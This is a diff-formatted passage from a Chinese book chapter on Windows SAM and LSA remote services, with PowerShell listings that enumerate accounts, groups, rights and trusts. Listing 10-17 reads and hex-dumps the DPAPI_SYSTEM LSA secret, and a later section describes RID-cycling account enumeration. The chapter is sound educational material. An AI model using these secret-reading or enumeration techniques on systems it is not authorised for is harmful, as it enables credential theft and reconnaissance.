+- 登录权利用于判断是否允许相应登录操作。例如允许网络登录，不表示自动允许读取某个共享文件。
+- 系统特权用于规定特定系统操作的资格。策略中已分配某项特权，不表示当前每个令牌都包含并启用了该特权。
+- 对象访问权限描述对某个对象的具体操作，例如读取文件数据或修改注册表值。通常由访问令牌、资源的保护规则及本次访问要求共同决定。
+
+组策略更新用户权利分配后，新的策略会在相应的策略刷新和后续登录、令牌创建过程中体现。已经创建的访问令牌不会因为策略数据库发生变化就自动更新。排查用户无法执行某项操作的原因时，应分别检查策略中的权利分配、当前令牌的实际用户和组属性，以及目标对象的安全描述符，不能只根据账户所属组推断其当前权限。
+
+参考：[Account Rights Constants](https://learn.microsoft.com/en-us/windows/win32/secauthz/account-rights-constants)、[Privileges](https://learn.microsoft.com/en-us/windows/win32/secauthz/privileges)、[Assigning Privileges to an Account](https://learn.microsoft.com/en-us/windows/win32/secbp/assigning-privileges-to-an-account)、[Access Rights and Access Masks](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-rights-and-access-masks)。
+
+### 远程 LSA 服务
+
+前面使用 `Get-LocalUser` 和 `Get-NtAccountRight` 等 PowerShell 命令查看本地账户和安全策略。这些命令通过 Windows 提供的管理接口访问相应服务，并不是直接解析 SAM 或 SECURITY 数据库文件。图 10-6 展示了应用程序如何通过系统接口访问 SAM 与 LSA 策略对象。
+
+![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure10-6.webp)
+
+图 10-6：LSA 的远程服务和对象
+
+以 `Get-LocalUser` 为例，该命令通过 Windows 账户管理接口枚举本地用户。账户记录由安全账户管理器（Security Account Manager，SAM）维护；SAM 也提供基于远程协议的管理接口，允许经过授权的客户端连接服务器，并访问域、用户、组和别名等对象。客户端必须先取得服务器和相应对象的句柄，再根据句柄授予的访问权限执行具体操作。
+
+另一方面，本地 LSA 策略数据由系统的 SECURITY 注册表配置单元及相关安全机制维护。应用程序通过 LSA 策略 API 查询或修改获准访问的策略对象；远程管理则可以使用 Windows 定义的 LSA 远程协议访问受支持的策略信息。LSA 策略对象与 SAM 用户、组对象属于不同的管理模型。
+
+SAM 远程协议（SAMR）与 LSA 远程协议（LSARPC）管理不同类别的安全信息，但都采用基于句柄和访问权限的对象管理方式。一般过程包括：
+
+- 客户端先连接目标服务，并打开服务器或策略对象。
+- 在取得所需访问权限后，再打开域、用户、组或策略等具体对象。
+- 服务根据对象的安全描述符、句柄授予的访问权限及操作要求，判断客户端能否执行相应操作。
+
+因此，能够连接服务并不意味着可以执行所有管理操作；后续每个对象和操作仍受到各自访问权限的约束。
+
+高级 PowerShell 命令可以在本机调用相关接口，而支持远程访问的协议也可用于经过授权的远程管理。为了理解其对象模型和权限检查行为，后续章节将通过底层 API 解释如何访问相应的账户及策略对象。
+
+#### SAM 远程服务
+
+Microsoft 在 *[MS-SAMR] SAM Remote Protocol* 规范中描述了 SAM 的远程管理协议。应用程序通常不需要自行实现该协议，而是可以使用 Windows 提供的 `SamConnect` API 连接到 SAM 服务。调用成功后会返回服务器连接句柄，后续打开域、用户、组或别名对象的操作都通过相应句柄完成。
+
+在 代码清单 10-9 中，我们使用 `Connect-SamServer` 命令建立到 SAM 的连接，该命令封装了 `SamConnect` API。
+
+```
+PS> $server = Connect-SamServer -ServerName 'localhost'
+PS> Format-NtSecurityDescriptor $server -Summary -MapGeneric
+<Owner> : BUILTIN\Administrators
+<Group> : BUILTIN\Administrators
+<DACL>
+Everyone: (Allowed)(None)(Connect|EnumerateDomains|LookupDomain|ReadControl)
+BUILTIN\Administrators: (Allowed)(None)(Full Access)
+NAMED CAPABILITIES\User Signin Support: (Allowed)(None)(GenericExecute|GenericRead)
+```
+
+
+*代码清单 10-9：连接到 SAM 并显示其安全描述符*
+
+可以通过 `-ServerName` 指定提供 SAM 服务的计算机。本例使用 *localhost* 连接本机；由于本机是该命令的默认目标，因此显式指定它只是为了让示例更清楚。连接对象本身也具有安全描述符，可以使用第 5 章介绍的 `Format-NtSecurityDescriptor` 查看其访问控制规则。
+
+> 注意
+>
+> *在 第 6 章 中，我们讨论了使用 `Set-NtSecurityDescriptor` 命令修改安全描述符。您可以使用它来授予其他用户对 SAM 的访问权限，但不建议这样做；如果操作不当，可能会授予低权限用户 SAM 访问权限，从而导致权限提升，甚至远程入侵 Windows 系统。*
+
+可以使用 `-Access` 指定连接 SAM 服务器时请求的访问权限。如果未指定，示例命令会请求由安全描述符允许的最大访问权限（`MAXIMUM_ALLOWED`）。SAM 服务器连接对象定义了以下访问权：
+
+Connect  允许连接到 SAM 服务器
+
+Shutdown  允许关闭 SAM 服务器
+
+Initialize  允许初始化 SAM 数据库
+
+CreateDomain  允许在 SAM 数据库中创建新域
+
+EnumerateDomains  允许枚举 SAM 数据库中的域
+
+LookupDomain  允许从 SAM 数据库中查找域信息
+
+建立 SAM 服务器连接至少需要获得 `Connect` 访问权。`Shutdown`、`Initialize` 和 `CreateDomain` 虽然仍出现在访问权定义中，但对应操作在现代 Windows SAM 服务中并非可供普通客户端使用的常规管理功能。不能仅因为这些访问权名称仍存在，就认为调用者可以实际执行相应操作。
+
+> 注意
+>
+> *Windows 对远程 SAM 管理实施了额外限制。即使 SAM 服务器对象的安全描述符授予了相应权限，远程调用者仍可能受到系统版本、安全策略和远程 SAM 限制机制的约束。因而，不能仅凭安全描述符就断定远程客户端一定能够枚举本地账户。域控制器上的 SAMR 行为与成员计算机的本地 SAM 管理也有所不同。*
+
+##### 域对象
+
+*域对象* 是 SAM 暴露的可安全资源。连接上的 EnumerateDomains 访问权限允许您枚举 SAM 数据库中的域名，而 LookupDomain 则允许您将这些名称转换为 SID，这是使用 SamOpenDomain API 打开域对象所必需的。
+
+PowerShell 在 Get-SamDomain 命令中实现了此 API。在 代码清单 10-10 中，我们使用它来检查 SAM 数据库中的域配置。
+
+
+```
+PS> Get-SamDomain -Server $server -InfoOnly
+Name     DomainId
+----     --------
+GRAPHITE S-1-5-21-2318445812-3516008893-216915059
+Builtin  S-1-5-32
+
+PS> $domain = Get-SamDomain -Server $server -Name "$env:COMPUTERNAME"
+PS> $domain.PasswordInformation
+MinimumLength : 7
+HistoryLength : 24
+Properties    : Complex
+MaximumAge    : 42.00:00:00
+MinimumAge    : 1.00:00:00
+```
+
+
+*代码清单 10-10：枚举并打开域*
+
+首先枚举 SAM 服务公开的域对象。指定 `-InfoOnly` 时，命令只返回域名称和 SID 等基本信息，不会为每个域打开可供后续操作的对象句柄。本例连接的是工作站，因此列出两个域：本地账户域 *GRAPHITE*，其 SID 为本机账户域 SID；以及内置域 *Builtin*，其中包含 *BUILTIN\Administrators* 等内置别名。
+
+如果连接的是域控制器，情况则不同。域控制器不维护成员计算机那样的本地用户账户数据库；SAMR 服务会将域账户管理请求映射到 Active Directory 中的域对象。因此，在域控制器上不能像在成员计算机上那样查询一套独立的本地用户账户。第 11 章将介绍如何通过 Active Directory 的原生目录协议访问域目录信息。
+
+也可以使用域名称或 SID 打开相应的 SAM 域对象。本例通过名称打开本地账户域。域对象本身是可安全保护的对象，打开时需要请求相应的访问权。常见访问权包括：
+
+ReadPasswordParameters  允许读取密码参数（如策略）
+
+WritePasswordParams  允许写入密码参数
+
+ReadOtherParameters  允许读取一般域信息
+
+WriteOtherParameters  允许写入一般域信息
+
+CreateUser  允许创建新用户
+
+CreateGroup  允许创建新组
+
+CreateAlias  允许创建新别名
+
+GetAliasMembership  允许获取别名的成员资格
+
+ListAccounts  允许枚举域中的用户、组或别名
+
+Lookup  允许查找用户、组或别名的名称或 ID
+
+AdministerServer  允许更改域配置，如域复制
+
+拥有适当的访问权限后，您可以读取或写入域对象的属性。例如，如果您获得了 ReadPasswordParameters 访问权限，您可以使用 PasswordInformation 属性查询域的密码策略，如我们在 代码清单 10-10 中所做的那样。
+
+获得 `ListAccounts` 访问权后，还可以通过域对象枚举该域中的三类 SAMR 对象：用户（User）、组（Group）和别名（Alias）。它们分别代表不同的账户和成员关系模型，下面逐一介绍。
+
+##### 用户对象
+
+SAMR 的*用户对象（User Object）*代表一个账户记录。在本例中，域对象是本机 SAM 的本地账户域，因此这些用户对象对应本地用户账户。可以使用 `SamOpenUser` API 或 NtObjectManager 的 `Get-SamUser` 命令打开用户对象。代码清单 10-11 展示如何枚举并查询本地账户。
+
+
+
+
+```
+PS> Get-SamUser -Domain $domain -InfoOnly
+Name               Sid
+----               ---
+admin              S-1-5-21-2318445812-3516008893-216915059-1001
+Administrator      S-1-5-21-2318445812-3516008893-216915059-500
+DefaultAccount     S-1-5-21-2318445812-3516008893-216915059-503
+Guest              S-1-5-21-2318445812-3516008893-216915059-501
+user               S-1-5-21-2318445812-3516008893-216915059-1002
+WDAGUtilityAccount S-1-5-21-2318445812-3516008893-216915059-504
+
+❶ PS> $user = Get-SamUser -Domain $domain -Name "WDAGUtilityAccount"
+PS> $user.UserAccountControl
+❷ AccountDisabled, NormalAccount
+PS> Format-NtSecurityDescriptor $user -Summary
+<Owner> : BUILTIN\Administrators
+<Group> : BUILTIN\Administrators
+<DACL>
+❸ Everyone: (Allowed)(None)(ReadGeneral|ReadPreferences|ReadLogon|ReadAccount|
+ChangePassword|ListGroups|ReadGroupInformation|ReadControl)
+❹ BUILTIN\Administrators: (Allowed)(None)(Full Access)
+GRAPHITE\WDAGUtilityAccount: (Allowed)(None)(WritePreferences|ChangePassword|
+ReadControl)
+```
+
+
+*代码清单 10-11：枚举域中的用户*
+
+这里返回的用户名和 SID 应与代码清单 10-1 中 `Get-LocalUser` 的结果对应。若要读取账户控制标志或安全描述符等详细信息，需要进一步打开具体的用户对象❶。
+
+打开用户对象后，可以查询其 `UserAccountControl` 标志。该字段包含多个描述账户状态和属性的标志，并非只表示账户是否启用。本例中的 *WDAGUtilityAccount* 带有 `AccountDisabled` 标志❷，与代码清单 10-1 中 `Enabled` 为 `False` 的结果一致。
+
+与 SAM 服务器连接和域对象一样，用户对象也具有自己的安全描述符。其 DACL 可以向不同主体授予以下用户对象访问权：
+
+ReadGeneral  允许读取常规属性；例如，用户名和全名属性
+
+ReadPreferences  允许读取首选项；例如，用户的文本代码页首选项
+
+WritePreferences  允许写入首选项；例如，用户的文本代码页首选项
+
+ReadLogon  允许读取登录配置和统计信息；例如，上次登录时间
+
+ReadAccount  允许读取账户配置；例如，用户账户控制标志
+
+WriteAccount  允许写入账户配置；例如，用户账户控制标志
+
+ChangePassword  允许更改用户密码
+
+ForcePasswordChange  允许强制更改用户密码
+
+ListGroups  允许列出用户的组成员身份
+
+ReadGroupInformation  当前未使用
+
+WriteGroupInformation  当前未使用
+
+这里值得关注的是 `ChangePassword` 与 `ForcePasswordChange`。前者用于允许用户在提供当前密码的情况下更改自己的密码，例如通过 `SamChangePassword` API 提交旧密码和新密码；如果旧密码验证失败，服务器就会拒绝更改请求。代码清单 10-11 中，*Everyone*❸ 和 *WDAGUtilityAccount* 自身都获得了 `ChangePassword` 访问权。
+
+管理员处理忘记密码等情况时，可能需要在不知道旧密码的前提下重设账户密码。具有 `ForcePasswordChange` 访问权的主体可以通过相应的 SAM 操作设置新密码，而不要求提供旧密码。代码清单 10-11 中，*Administrators* 组通过完全访问权获得了这一能力❹。这里的两种访问权用途不同：前者支持用户验证旧密码后自行更改，后者允许受信任的管理主体重设密码。
+
+##### 组对象
+
+SAMR 的*组对象（Group Object）*表示本地账户域中的域组（Domain Group），与稍后介绍的别名对象不同。组成员关系会参与用户登录时的身份和组信息构造。可以使用 `Get-SamGroup` 枚举域组，并使用 `Get-SamGroupMember` 查看其成员，如代码清单 10-12 所示。
+
+
+
+
+```
+PS> Get-SamGroup -Domain $domain -InfoOnly
+Name Sid
+---- ---
+None S-1-5-21-2318445812-3516008893-216915059-513
+❶ PS> $group = Get-SamGroup $domain -Name "None"
+❷ PS> Get-SamGroupMember -Group $group
+RelativeId                           Attributes
+----------                           ----------
+       500 Mandatory, EnabledByDefault, Enabled
+       501 Mandatory, EnabledByDefault, Enabled
+       503 Mandatory, EnabledByDefault, Enabled
+       504 Mandatory, EnabledByDefault, Enabled
+      1001 Mandatory, EnabledByDefault, Enabled
+      1002 Mandatory, EnabledByDefault, Enabled
+```
+
+
+*代码清单 10-12：列出域组对象并枚举成员*
+
+这里的输出可能会让人疑惑：为什么没有出现代码清单 10-4 中 `Get-LocalGroup` 列出的那些组？反而出现了此前没有看到的 *None* 组？原因在于，`Get-LocalGroup` 主要列出本地账户域和 *BUILTIN* 域中的别名对象，而本例查询的是本地账户域中的 SAMR 组对象。两类对象的用途和成员关系表示方式不同。
+
+首先，`Get-LocalGroup` 会将本地账户域和 *BUILTIN* 域中的别名对象统一呈现为本地组。代码清单 10-12 只枚举本地账户域中的 SAMR Group，因此不会显示 *BUILTIN\Administrators* 等属于 *BUILTIN* 域的别名对象。
+
+其次，*None* 是本地账户域中的特殊组对象，RID 为 513。它用于表示本地用户账户的默认主组关系，不是供管理员像普通本地别名那样管理的常规安全组，因此高层的 `Get-LocalGroup` 不会将它作为普通本地组列出。新建本地用户时，SAM 会为账户设置相应的默认主组 RID。
+
+打开 *None* 组❶，并使用 `Get-SamGroupMember` 枚举成员❷，可以看到成员以相对标识符（RID）表示，并附带相应的组属性。由于组成员记录使用当前域中的 RID，而不是任意完整 SID，这种 SAMR Group 的成员关系局限于同一账户域中的主体。它与可以包含跨域 SID 的 Alias 对象不同。
+
+本例中的域对象默认安全描述符没有向普通主体授予 `CreateGroup` 访问权。该权限用于创建新的 SAMR Group 对象。对于一般本地账户管理，Windows 更常通过 Alias 对象表示可管理的本地组；因此，不应将这里的 Group 对象与 `Get-LocalGroup` 显示的本地组简单等同。
+
+##### 别名对象
+
+第三类对象是*别名（Alias）对象*。这类对象对应通常所说的本地组，也是 `Get-LocalGroup` 等高层账户管理命令主要呈现的对象类型。例如，*BUILTIN* 域中包含 *BUILTIN\Administrators* 等内置别名，这些别名用于定义本机资源访问时常见的本地组成员关系。
+
+如代码清单 10-13所示，我们可以使用`Get-SamAlias`命令枚举域中的别名，并使用`Get-SamAliasMember`查询其成员。
+
+
+
+
+```
+PS> Get-SamAlias -Domain $domain -InfoOnly
+Name          Sid
+----          ---
+❶ Awesome Users S-1-5-21-2318445812-3516008893-216915059-1004
+
+❷ PS> $alias = Get-SamAlias -Domain $domain -Name "Awesome Users"
+❸ PS> Get-SamAliasMember -Alias $alias
+Name                     Sid
+----                     ---
+NT AUTHORITY\INTERACTIVE S-1-5-4
+GRAPHITE\admin           S-1-5-21-2318445812-3516008893-216915059-1001
+```
+
+
+*代码清单 10-13：列出域别名对象并枚举成员*
+
+本例中，本地账户域包含一个名为 *Awesome Users* 的别名❶。按名称打开该对象❷，再使用 `Get-SamAliasMember` 查询其成员❸。与 SAMR Group 仅使用本域 RID 表示成员不同，Alias 成员记录保存完整 SID，因此可以包含来自其他域或本机内置主体的成员。这使 Alias 更适合表达 Windows 管理员熟悉的本地组成员关系。
+
+Group 与 Alias 对象都支持成员管理、信息读取和信息写入等访问操作，但各自定义的访问掩码值并不相同。常见操作包括：
+
+AddMember  允许向对象添加新成员
+
+RemoveMember  允许从对象中移除成员
+
+ListMembers  允许列出对象的成员
+
+ReadInformation  允许读取对象的属性
+
+WriteAccount  允许写入对象的属性
+
+至此，我们完成了对SAM远程服务的讨论。接下来，让我们快速了解一下第二个远程服务，它允许你访问域策略。
+
+#### 域策略远程服务
+
+微软在*MS-LSAD*中记录了用于访问LSA策略（从而访问SECURITY数据库）的协议。我们可以使用`LsaOpenPolicy` Win32 API连接到LSA策略，该API返回一个句柄供后续调用使用。PowerShell通过`Get-LsaPolicy`命令公开此API，如代码清单 10-14所示。
+
+
+
+
+```
+PS> $policy = Get-LsaPolicy
+PS> Format-NtSecurityDescriptor $policy -Summary
+<Owner> : BUILTIN\Administrators
+<Group> : NT AUTHORITY\SYSTEM
+<DACL>
+NT AUTHORITY\ANONYMOUS LOGON: (Denied)(None)(LookupNames)
+BUILTIN\Administrators: (Allowed)(None)(Full Access)
+Everyone: (Allowed)(None)(ViewLocalInformation|LookupNames|ReadControl)
+NT AUTHORITY\ANONYMOUS LOGON: (Allowed)(None)(ViewLocalInformation|LookupNames)
+--snip--
+```
+
+
+*代码清单 10-14：打开LSA策略，查询其安全描述符，并查找SID*
+
+首先，我们在本地系统上打开LSA策略。如果访问的不是本地系统，可以使用`SystemName`参数指定要访问的系统。LSA策略是一个可安全保护的对象，我们可以查询其安全描述符，如这里所示，前提是我们具有`ReadControl`访问权限。
+
+调用`Get-LsaPolicy`命令时，可以通过`Access`参数指定以下一种或多种打开策略的访问权限：
+
+ViewLocalInformation  允许查看策略信息
+
+ViewAuditInformation  允许查看审计信息
+
+GetPrivateInformation  允许查看私有信息
+
+TrustAdmin  允许管理域信任配置
+
+CreateAccount  允许创建新的账户对象
+
+CreateSecret  允许创建新的机密对象
+
+CreatePrivilege  允许创建新的特权（不支持）
+
+SetDefaultQuotaLimits  允许设置默认配额限制（不支持）
+
+SetAuditRequirements  允许设置审计事件配置
+
+AuditLogAdmin  允许管理审计日志
+
+ServerAdmin  允许管理服务器配置
+
+LookupNames  允许查找账户的SID或名称
+
+Notification  允许接收策略更改的通知
+
+打开策略对象并获得相应访问权限后，客户端便可以查询或管理 LSA 所维护的策略信息。LSA 策略接口还提供三类可安全保护的对象：账户（Account）、机密（Secret）和受信任域（Trusted Domain）。它们与 SAMR 中的用户、组和别名对象不同，分别用于管理账户权利分配、保存系统机密，以及维护域间信任信息。以下各节将分别介绍这些对象。
+
+##### 账户对象
+
+LSA 的*账户对象（Account Object）*不同于前面通过 SAMR 打开的用户对象。它并不代表一条本地用户账户记录，而是用于保存分配给某个 SID 的特权和登录权利等信息。若要为某个用户或组分配特定权利，LSA 策略数据库中需要存在与该 SID 对应的账户对象；随后，管理员才能在该对象上设置相应的权利。
+
+如果策略句柄具有 `CreateAccount` 访问权，可以使用 `LsaCreateAccount` 创建账户对象。不过，常见的账户权利管理工具通常会在需要时处理账户对象的创建和打开，管理员一般不必直接调用该 API。代码清单 10-15 展示了如何枚举和打开现有账户对象。
+
+
+
+
+```
+❶ PS> $policy = Get-LsaPolicy -Access ViewLocalInformation
+❷ PS> Get-LsaAccount -Policy $policy -InfoOnly
+Name                                Sid
+----                                ---
+Window Manager\Window Manager Group S-1-5-90-0
+NT VIRTUAL MACHINE\Virtual Machines S-1-5-83-0
+NT SERVICE\ALL SERVICES             S-1-5-80-0
+NT AUTHORITY\SERVICE                S-1-5-6
+BUILTIN\Performance Log Users       S-1-5-32-559
+--snip--
+
+PS> $sid = Get-NtSid -KnownSid BuiltinUsers
+❸ PS> $account = Get-LsaAccount -Policy $policy -Sid $sid
+PS> Format-NtSecurityDescriptor -Object $account -Summary
+<Owner> : BUILTIN\Administrators
+<Group> : NT AUTHORITY\SYSTEM
+<DACL>
+❹ BUILTIN\Administrators: (Allowed)(None)(Full Access)
+Everyone: (Allowed)(None)(ReadControl)
+```
+
+
+*代码清单 10-15：列出并打开LSA账户对象*
+
+首先以 `ViewLocalInformation` 权限打开 LSA 策略对象❶，再使用 `Get-LsaAccount` 枚举可见的账户对象❷。输出中包含服务 SID、内置组和其他系统主体，而不是前面通过 SAMR 枚举的本地用户账户。这是因为 LSA 账户对象按 SID 保存权利分配信息，其集合与 SAM 用户数据库并不相同。
+
+可以通过 SID 打开具体账户对象。本例打开 *BUILTIN\Users* 对应的账户对象❸。账户对象具有自己的安全描述符，因此能否读取或修改其中的权利信息，还取决于该对象的 DACL。示例中，*Administrators* 获得完全访问权❹，而 *Everyone* 仅获得 `ReadControl`，这并不包含读取账户权利数据所需的 `View` 权限。账户对象定义的主要访问权包括：
+
+View  启用查看账户对象的信息，如特权和登录权限
+
+AdjustPrivileges  启用调整已分配的特权
+
+AdjustQuotas  启用调整用户配额
+
+AdjustSystemAccess  启用调整已分配的登录权限
+
+如果我们以管理员身份重新运行 代码清单 10-15 中的命令，我们就可以使用账户对象来枚举特权和登录权限，如 代码清单 10-16 所示。
+
+
+
+
+```
+PS> $account.Privileges
+Name                          Luid              Enabled
+----                          ----              -------
+SeChangeNotifyPrivilege       00000000-00000017 False
+SeIncreaseWorkingSetPrivilege 00000000-00000021 False
+SeShutdownPrivilege           00000000-00000013 False
+SeUndockPrivilege             00000000-00000019 False
+SeTimeZonePrivilege           00000000-00000022 False
+
+PS> $account.SystemAccess
+InteractiveLogon, NetworkLogon
+```
+
+
+*代码清单 10-16：枚举特权和登录权限*
+
+这里可以看到，特权与登录权利在账户对象中采用不同的数据表示方式。特权以 LUID（Locally Unique Identifier）列表保存，这与访问令牌中用于标识特权的方式相同；登录权利则通过 `SystemAccess` 属性中的位标志表示。
+
+这是 LSA 内部账户对象数据模型的差异。更高层的账户权利 API 将这些不同表示统一为名称与 SID 的形式，因此 `Get-NtAccountRight` 等命令更适合日常查询和修改。直接操作 LSA 账户对象时，则需要理解底层字段及其权限要求。
+
+##### 秘密对象
+
+LSA 可以为 Windows 组件和服务保存需要保护的敏感数据，并通过 *Secret 对象* 提供相应的管理接口。Secret 对象通常保存服务凭据、密钥材料或其他安全配置数据。创建 Secret 需要策略句柄具有 `CreateSecret` 权限。代码清单 10-17 展示如何打开并查询一个现有的 LSA Secret。
+
+
+
+
+```
+PS> $policy = Get-LsaPolicy
+❶ PS> $secret = Get-LsaSecret -Policy $policy -Name "DPAPI_SYSTEM"
+❷ PS> Format-NtSecurityDescriptor $secret -Summary
+<Owner> : BUILTIN\Administrators
+<Group> : NT AUTHORITY\SYSTEM
+<DACL>
+BUILTIN\Administrators: (Allowed)(None)(Full Access)
+Everyone: (Allowed)(None)(ReadControl)
+
+❸ PS> $value = $secret.Query()
+PS> $value
+CurrentValue    CurrentValueSetTime  OldValue        OldValueSetTime
+------------    -------------------  --------        ---------------
+{1, 0, 0, 0...} 3/12/2021 1:46:08 PM {1, 0, 0, 0...} 11/18 11:42:47 PM
+
+❹ PS> $value.CurrentValue | Out-HexDump -ShowAll
+          00 01 02 03 04 05 06 07 08 09 0A 0B 0C 0D 0E 0F  - 0123456789ABCDEF
+-----------------------------------------------------------------------------
+00000000: 01 00 00 00 3B 14 CB FB B0 83 3D DF 98 A5 42 F9  - ....;.....=...B.
+00000010: 65 64 4B B5 95 63 E1 E8 9C C8 00 C0 80 0C 71 E0  - edK..c........q.
+00000020: C3 46 B1 43 A4 96 0E 65 5E B1 EC 46              - .F.C...e^..F
+```
+
+
+*代码清单 10-17：打开和检查 LSA 秘密*
+
+我们首先打开策略，然后使用 `Get-LsaSecret` 命令按名称打开一个秘密 ❶。没有 API 可以枚举存储的秘密；您必须知道它们的名称才能打开它们。本例打开名为 *DPAPI_SYSTEM* 的系统 Secret。它保存 DPAPI 用于机器范围数据保护操作的系统级密钥材料。DPAPI（Data Protection API）用于保护应用程序和系统保存的敏感数据；用户范围的 DPAPI 主密钥通常与用户凭据及登录上下文相关联，而机器范围的 DPAPI 操作则使用系统级密钥材料。`DPAPI_SYSTEM` 并不是所有用户 DPAPI 主密钥的统称，也不应简单描述为“用来加密用户密码的系统主密钥”。
+
+Secret 对象也具有安全描述符，可以通过 DACL 控制哪些主体能够设置或查询其值❷。主要访问权包括：
+
+SetValue  启用设置秘密的值
+
+QueryValue  启用查询秘密的值
+
+拥有 `QueryValue` 权限后，可以调用对象的 `Query` 方法读取 Secret 内容❸。返回结果包含当前值、上一次保存的值，以及对应的更新时间。代码清单 10-17 将当前值以十六进制形式显示❹。Secret 的具体数据格式由使用它的 Windows 组件定义；本例只展示如何通过 LSA 接口读取，不进一步解析 DPAPI_SYSTEM 的内部结构。
+
+##### 受信任域对象
+
+第三类对象是受信任域对象（Trusted Domain Object，TDO）。它保存本域与其他 Windows 域或受支持 Kerberos Realm 之间的信任信息。对于 AD DS 域，相关信任状态也以目录中的 `trustedDomain` 对象形式保存；LSA 策略接口提供了访问这些信任信息的另一种对象模型。
+
+代码清单 10-18 展示了如何在域控制器上打开策略，然后查询受信任域列表的示例。
+
+
+
+
+```
+PS> $policy = Get-LsaPolicy -ServerName "PRIMARYDC"
+PS> Get-LsaTrustedDomain -Policy $policy -InfoOnly
+Name                      TrustDirection TrustType
+----                      -------------- ---------
+engineering.mineral.local BiDirectional  Uplevel
+sales.mineral.local       BiDirectional  Uplevel
+```
+
+
+*代码清单 10-18：枚举域控制器的信任关系*
+
+可以使用 AD 管理工具查看域信任，也可以通过 LSA 策略接口查询受信任域对象。下面的补充内容将目录中的 `trustedDomain` 对象与 LSA 信任模型联系起来；第 11 章还会介绍如何使用 Active Directory PowerShell 模块查看信任配置。
+
+> 注意
+>
+> *TDO 虽然通过 LSA 策略接口呈现为可安全保护的对象，但 LSA 远程策略接口并不提供用于修改其安全描述符的常规操作。对于 AD DS 中的 TDO，相关目录对象安全描述符由 Active Directory 管理，需要通过适用的目录管理接口进行配置；不能将 LSA 策略句柄与 AD 目录对象句柄混为一谈。*
+
+###### 补充原理：Trusted Domain Object 与信任密钥
+
+TDO 是域命名上下文中的目录对象，通常位于 CN=System 容器下。假设资源域 resource.example.test 与账户域 accounts.example.test 建立单向信任，资源域上的 TDO 记录对账户域的信任配置，账户域也具有对应的信任状态。域间信任不是一个跨两个目录数据库共享的单一对象；两侧状态各自存储、管理和复制。
+
+| 属性 | 主要含义 |
+| --- | --- |
+| trustPartner、flatName | 对端的 DNS 名称及适用的平面名称 |
+| securityIdentifier | 适用 Windows 域对端的 SID |
+| trustDirection | 从当前域观察的信任方向 |
+| trustType | 对端的信任类型，例如基于 AD 的 Windows 域或非 Windows Kerberos Realm |
+| trustAttributes | 传递性、林内或林间范围、隔离及其他信任行为标志 |
+| msDS-TrustForestTrustInfo | 林信任涉及的名称后缀、域名称及域 SID 等信息 |
+| msDS-SupportedEncryptionTypes | 适用信任的加密类型信息 |
+| trustAuthIncoming、trustAuthOutgoing | 方向相关的受保护信任认证材料 |
+
+MS-ADTS 的 trustDirection 采用位标志表示方向：
+
+| 当前域 TDO 的值 | 含义 |
+| --- | --- |
+| 0 | 禁用该信任 |
+| 1（Inbound） | 对端信任当前域 |
+| 2（Outbound） | 当前域信任对端 |
+| 3（Bidirectional） | 双方互相信任 |
+
+因此在前面的单向例子中，资源域的 TDO 方向为 2，账户域的对应方向为 1。双向信任包含两个方向，不意味着必须使用同一份长期认证材料。两端 TDO 中与同一方向对应的信任认证信息使相应认证机构能够建立可验证的跨域凭据关系。
+
+应区分信任认证材料、由其导出或管理的协议密钥以及一次 Kerberos 交换产生的会话密钥。信任密钥用于相应的域间票据保护等认证机制，不是域用户密码、计算机账户密码或任意服务的长期密钥。Netlogon 还承担适用的信任维护和验证职责。信任认证材料具有受保护的秘密属性语义，普通 LDAP 查询不能读取它们；了解 TDO 的字段不等于可以访问这些秘密。
+
+trustAttributes 与 trustDirection 也是不同概念。例如 NON_TRANSITIVE 约束传递性，WITHIN_FOREST 表示林内关系，FOREST_TRANSITIVE 表示相应林信任，QUARANTINED_DOMAIN 和 CROSS_ORGANIZATION 则与不同的安全边界处理规则有关。信任状态的管理显示通常由这些信息共同解释，而不是由单个整数决定所有行为。实际支持的标志和密钥类型取决于信任类型、系统版本及安全配置。
+
+参考：[MS-ADTS：Essential Attributes of a Trusted Domain Object](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/c9efe39c-f5f9-43e9-9479-941c20d0e590)、[trustAuthInfo Attributes](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/c964fca9-c50e-426a-9173-5bf3cb720e2e)、[trustDirection](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/5026a939-44ba-47b2-99cf-386a9e674b04)、[MS-LSAD：Trusted Domain Object Data Model](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-lsad/0228f75e-9725-479c-b4cd-1cacd667343c)。
+
+##### 名称查找与映射
+
+如果你获得LookupNames访问权限，域策略远程服务将允许你将SID转换为名称，反之亦然。例如，如代码清单 10-19所示，你可以使用`Get-LsaName` PowerShell命令指定一个或多个SID，以接收相应的用户和域。你也可以指定一个名称，并使用`Get-LsaSid`接收SID。
+
+
+
+
+```
+PS> $policy = Get-LsaPolicy -Access LookupNames
+PS> Get-LsaName -Policy $policy -Sid "S-1-1-0", "S-1-5-32-544"
+Domain  Name           Source  NameUse
+------  ----           ------  -------
+        Everyone       Account WellKnownGroup
+BUILTIN Administrators Account Alias
+
+PS> Get-LsaSid -Policy $policy -Name "Guest" | Select-Object Sddl
+Sddl
+----
+S-1-5-21-2318445812-3516008893-216915059-501
+```
+
+
+*代码清单 10-19：从策略中查找SID或名称*
+
+在较早的 Windows 配置中，匿名用户可能获得 LSA 策略对象的 `LookupNames` 权限，从而利用名称查找接口探测本机或域中的账户信息。攻击者可以结合 SID 的 RID 范围进行枚举，这类方法通常称为 *RID 枚举（RID Cycling）*。现代 Windows 默认会限制匿名主体对名称查找接口的访问，但具体行为仍取决于系统版本和安全策略。经过身份验证的普通域用户在某些环境中仍可能通过其他目录或 SAMR 接口枚举账户，因此不能将 LSA 的匿名访问限制理解为完全消除了 RID 枚举风险。
+
+Windows 还允许为某些未注册在 SAM 或 AD 中的 SID 建立名称映射，使系统能够将 SID 解析为可读名称。Win32 API `LsaManageSidNameMapping` 用于管理这类映射；服务控制管理器（SCM）会利用它注册服务 SID，以便通过安全描述符控制服务资源的访问。应用程序也可以调用该 API，但必须满足以下限制：
+
+- 调用者必须启用 `SeTcbPrivilege`，并且只能管理本机 LSA 中的名称映射。
+- 要注册的 SID 必须属于 NT 安全机构（`S-1-5`）。
+- 域 SID 的首个相对标识符必须位于 80 至 111 的允许范围内。
+- 必须先注册域 SID，之后才能在该域 SID 下注册子 SID。
+
